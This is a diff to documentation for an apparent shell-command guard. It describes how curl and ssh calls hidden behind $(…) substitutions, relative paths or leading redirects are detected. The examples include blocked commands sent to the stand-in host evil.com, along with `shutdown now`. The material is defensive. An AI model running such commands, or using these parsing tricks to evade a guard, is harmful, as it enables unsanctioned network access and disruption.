@@ -96,14 +96,27 @@ allowed). An input redirection and its target are skipped the same way
 (`curl http://localhost < in.txt` stays allowed).
 
 An unquoted `$(…)` substitution that occupies an option value no longer ends
-the argument scan: the substitution is one word (the shell hands the client a
-single argument, glued pieces such as `$(date +%F).html` included) and the
-arguments continue after it. The substitution is kept as the option value
-(`curl -X $(echo POST) http://localhost:3000` stays allowed) and its content
-is never read as a target, while the request behind it is found
-(`curl -X $(echo POST) http://evil.com`, `curl -sX $(echo POST)
+the argument scan: the substitution is part of one word (the shell hands the
+client a single argument, glued pieces such as `$(date +%F).html` and
+mid-word substitutions such as `a$(date)b$(id).html` included) and the
+arguments continue after it. A word that ends with `$` right before the `(`
+of a substitution counts, and a process substitution `<(…)` / `>(…)` as an
+option value is one word the same way. The substitution is kept as the
+option value (`curl -X $(echo POST) http://localhost:3000` stays allowed)
+and its content is never read as a target, while the request behind it is
+found (`curl -X $(echo POST) http://evil.com`, `curl -sX $(echo POST)
 http://evil.com`, `curl -o $(date +%F).html http://evil.com`,
-`curl -H $(cat header.txt) http://evil.com` are blocked).
+`curl -H $(cat header.txt) http://evil.com` and
+`curl -o a$(date)b$(id).html http://evil.com` are blocked);
+`curl -K <(echo a) http://localhost:3000` keeps its previous blocked verdict
+because the process substitution is the config value.
+
+A client written with a relative path in command position is a client too:
+`./bin/curl`, `bin/curl`, `../x/ssh` and `~/bin/curl` are matched on their
+base name when the word is in command position, for every client. The word
+keeps its meaning as an argument (`ls ./bin/curl`, `cd curl/` stay allowed)
+and a script whose name merely starts with a client name is not a client
+(`./curl.sh http://evil.com` stays allowed).
 
 The apostrophe inside a `${…}` expansion read through the word scan is an
 ordinary character, so a redirection target such as `"${x:-it's}"` no longer
@@ -116,7 +129,13 @@ is found by every rule that asks for the command position, not only by the
 network guard: `>o eval "curl http://evil.com"` and `2>&1 eval
 "curl http://evil.com"` are blocked, while `cmd &>o eval "curl
 http://evil.com"` stays allowed (`eval` is an argument of `cmd`, like
-`echo hi >|o curl http://evil.com`).
+`echo hi >|o curl http://evil.com`). The walk reads the leading redirect from
+the word scan: the target word of a redirection is only skipped when a real
+word of the same command already stands before the redirect, so `echo a
+2>&1 shutdown now`, `npm test 2>&1 shutdown now` and `echo a >| o shutdown
+now` keep `shutdown` an argument of the earlier command, while `> o shutdown
+now` and `ls | > o shutdown now` run `shutdown` as the command and are
+blocked by the system guard.
 
 - **Only loopback is trusted**: `localhost`, `*.localhost`, `127.0.0.0/8`,
   `::1`, IPv4-mapped `::ffff:127.x.x.x` and `0.0.0.0`. Private networks,
